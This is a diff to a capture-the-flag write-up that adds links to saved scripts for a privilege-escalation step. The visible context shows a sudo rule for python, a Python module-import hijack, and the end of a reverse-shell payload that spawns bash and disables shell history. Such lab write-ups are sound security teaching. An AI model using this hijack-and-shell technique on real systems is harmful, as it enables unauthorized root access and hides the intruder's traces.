@@ -108,6 +108,8 @@ User meliodas may run the following commands on ubuntu:
     (ALL) NOPASSWD: /usr/bin/python* /home/meliodas/bak.py
 ```
 
+The recovered backup program is stored as [bak.py](../../../scripts/website-backup/bak.py).
+
 ### The python path checks the current directory first, so we can create a fake python library to hijack the module import
 
 ```bash
@@ -143,6 +145,8 @@ os.putenv("HISTFILE",'/dev/null')
 pty.spawn("/bin/bash")
 s.close()
 ```
+
+The recorded module is stored as [zipfile-shim-root-shell.py](../../../scripts/website-backup/zipfile-shim-root-shell.py).
 
 ### Execution
 ```bash
